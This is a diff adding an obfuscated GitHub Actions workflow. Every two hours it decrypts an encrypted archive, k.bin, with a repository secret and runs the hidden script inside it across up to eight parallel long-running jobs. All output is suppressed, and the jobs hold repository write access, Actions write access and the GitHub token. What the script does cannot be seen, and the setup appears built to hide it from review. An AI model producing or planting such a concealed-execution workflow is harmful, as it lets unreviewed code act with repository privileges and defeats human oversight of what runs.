@@ -1,0 +1,43 @@
+name: k
+on:
+  schedule:
+    - {cron: "17 1,3,5,7,9,11,13,15,17,19,21,23 * * *"}
+  workflow_dispatch:
+permissions: {}
+concurrency:
+  group: k
+jobs:
+  n:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    permissions: {contents: read}
+    outputs: {i: "${{ steps.n.outputs.i }}"}
+    steps:
+      - uses: actions/checkout@11d5960a326750d5838078e36cf38b85af677262
+        with: {sparse-checkout: k.bin, sparse-checkout-cone-mode: false}
+      - id: n
+        env: {K: "${{ secrets.K }}"}
+        run: echo "i=$(mkdir -p "$RUNNER_TEMP/k"; openssl enc -d -aes-256-cbc -pbkdf2 -iter 200000 -pass env:K -in k.bin 2>/dev/null | tar xz -C "$RUNNER_TEMP/k"; bash "$RUNNER_TEMP/k/k.sh" plan 2>/dev/null | tail -1)" >> "$GITHUB_OUTPUT"
+  a:
+    needs: n
+    if: needs.n.outputs.i != '[]' && needs.n.outputs.i != ''
+    runs-on: ubuntu-latest
+    timeout-minutes: 350
+    permissions: {contents: write}
+    strategy: {fail-fast: false, max-parallel: 8, matrix: {i: "${{ fromJSON(needs.n.outputs.i) }}"}}
+    steps:
+      - uses: actions/checkout@11d5960a326750d5838078e36cf38b85af677262
+        with: {sparse-checkout: k.bin, sparse-checkout-cone-mode: false}
+      - env: {K: "${{ secrets.K }}", I: "${{ matrix.i }}"}
+        run: mkdir -p "$RUNNER_TEMP/k"; openssl enc -d -aes-256-cbc -pbkdf2 -iter 200000 -pass env:K -in k.bin 2>/dev/null | tar xz -C "$RUNNER_TEMP/k"; bash "$RUNNER_TEMP/k/k.sh" mano "$I" > /dev/null 2>&1
+  z:
+    needs: a
+    if: always() && needs.a.result != 'skipped'
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    permissions: {contents: write, actions: write}
+    steps:
+      - uses: actions/checkout@11d5960a326750d5838078e36cf38b85af677262
+        with: {sparse-checkout: k.bin, sparse-checkout-cone-mode: false}
+      - env: {K: "${{ secrets.K }}", GH_TOKEN: "${{ github.token }}"}
+        run: mkdir -p "$RUNNER_TEMP/k"; openssl enc -d -aes-256-cbc -pbkdf2 -iter 200000 -pass env:K -in k.bin 2>/dev/null | tar xz -C "$RUNNER_TEMP/k"; bash "$RUNNER_TEMP/k/k.sh" fin > /dev/null 2>&1
